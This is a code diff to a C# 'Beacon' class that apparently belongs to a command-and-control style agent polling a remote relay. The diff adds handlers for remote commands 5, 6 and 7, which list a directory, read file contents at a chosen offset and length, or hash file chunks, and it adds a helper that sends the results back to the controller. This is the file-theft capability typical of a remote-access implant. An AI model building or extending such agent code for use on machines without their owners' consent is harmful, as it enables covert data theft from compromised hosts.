@@ -22,6 +22,7 @@ namespace CSharpAgent
     //     re-delivery, not by burning CPU against a dead relay.
     internal static class Beacon
     {
+        
         internal static void Run(string beaconUrl)
         {
 #if DEBUG
@@ -261,6 +262,52 @@ namespace CSharpAgent
                 }
 #endif
             }
+            if(command[0] == 5 || command[0]==6 || command[0] == 7)
+            {
+                try
+                {
+                    byte[] body;
+                    if(command[0] == 5)
+                    {
+                        var path = FileSystemCommands.DecodePath(command, 5);
+                        body = path == null ? null : FileSystemCommands.GetDirectoryContent(path);
+                    }
+                    else
+                    {
+                        if (command.Length < 5 + 16 + 2)
+                            return Reply(1, corrId);
+                        var path = FileSystemCommands.DecodePath(command, 5 + 16);
+                        if (path == null)
+                            body = null;
+                        else if (command[0] == 6)
+                            body = FileSystemCommands.GetFileContent(path,
+                                BitConverter.ToUInt64(command, 5 + 8),  
+                                BitConverter.ToUInt64(command, 5));
+                        else
+                            body = FileSystemCommands.GetFileChunkHash(path,
+                                BitConverter.ToUInt64(command, 5 + 8),
+                                BitConverter.ToUInt64(command, 5));  
+                    }
+#if DEBUG
+                    if (body == null)
+                        Diag.Show("[fs] 0x0" + command[0],
+                            "filesystem operation failed — replying status 1 (path/open/read/encode failure; see Fs.cs)");
+#endif
+                    return body == null ? Reply(1, corrId) : ReplyWithBody(0, corrId, body);
+                }
+#if DEBUG
+                catch (Exception ex)
+                {
+                    Diag.Show("[exit] fs 0x0" + command[0] + " threw", Diag.Describe(ex));
+                    return Reply(1, corrId);
+                }
+#else
+                catch (Exception)
+                {
+                    return Reply(1, corrId);
+                }
+#endif
+            }
             return Reply(2, corrId);
         }
 
@@ -270,6 +317,16 @@ namespace CSharpAgent
             var frame = new byte[8];
             BitConverter.GetBytes(status).CopyTo(frame, 0);
             BitConverter.GetBytes(corrId).CopyTo(frame, 4);
+            return frame;
+        }
+
+        private static byte[] ReplyWithBody(uint status, uint corrId, byte[] body)
+        {
+            var frame = new byte[8 + body.Length];
+            BitConverter.GetBytes(status).CopyTo(frame, 0);
+            BitConverter.GetBytes(corrId).CopyTo(frame, 4);
+            for (var i = 0; i < body.Length; i++)
+                frame[8 + i] = body[i];
             return frame;
         }
 
